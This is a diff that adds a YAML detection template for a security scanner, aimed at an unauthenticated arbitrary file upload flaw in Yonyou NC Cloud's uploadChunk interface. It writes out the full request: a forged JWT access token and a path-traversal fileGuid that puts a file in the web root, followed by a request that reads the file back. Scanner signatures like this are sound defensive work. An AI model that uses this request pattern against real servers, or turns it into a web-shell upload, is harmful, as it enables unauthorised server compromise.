@@ -1,0 +1,83 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-3086
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /ncchr/pm/fb/attachment/uploadChunk?fileGuid=/../../../nccloud/&chunk=1&chunks=1
+    Headers: |-
+      Content-Type: multipart/form-data; boundary=024ff46f71634a1c9bf8ec5820c26fa9
+      accessTokenNcc: eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VyaWQiOiIxIn0.F5qVK-ZZEgu3WjlzIANk2JXwF49K5cBruYMnIOxItOQ
+    PostData: |-
+      --024ff46f71634a1c9bf8ec5820c26fa9
+      Content-Disposition: form-data; name="file"; filename=".tsread4831.txt"
+
+      tsstest123
+      --024ff46f71634a1c9bf8ec5820c26fa9--
+    AdditionalParams: ""
+    Remark: 第1步：知识补全探测请求
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /nccloud/.tsread4831.txt
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第2步：知识补全探测请求
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: tsstest123
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 68
+Author: TestSecScan
+CweId: CWE-200
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - file-upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 用友NC cloud uploadChunk 存在任意文件上传
+    Description: |-
+      NC Cloud是用友推出的大型企业数字化平台。 用友NC cloud uploadChunk 存在任意文件上传，攻击者可利用此漏洞获取服务器权限。
+      按预期响应特征判定：响应包含特征串「tsstest123」即判定。 依据：公知利用特征：用友NC Cloud uploadChunk接口未授权文件上传（accessTokenNcc为公知的{"userid":"1"}伪造JWT，fileGuid=/../../../nccloud/写入webapps根）；原文响应截图为{"message":"操作成功!!",...}且按multipart文件名落盘，原文上传.Ivoz0.txt与回读.UYskJ.txt为两次运行的疏漏，按文件名保留语义处理，故置信度略降。
+      响应特征随版本/部署变化时漏报；命中后建议人工复核确认。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: app="用友-NC-Cloud" - 登录页面
+  en:
+    Name: Yonyou Exploitation (Response Signature)
+    Description: |-
+      Judged by expected response signature: "tsstest123".
+      Misses when the response signature changes by version; review after a hit.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by vulnerability type after a hit.
+    AffectedProducts: Yonyou
+PocType: yaml
+AddTime: 2026-11-01T00:00:00+08:00
+References: https://www.yuque.com/xiaokp7/ocvun2/lkh6cs7q99qbg4ch
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
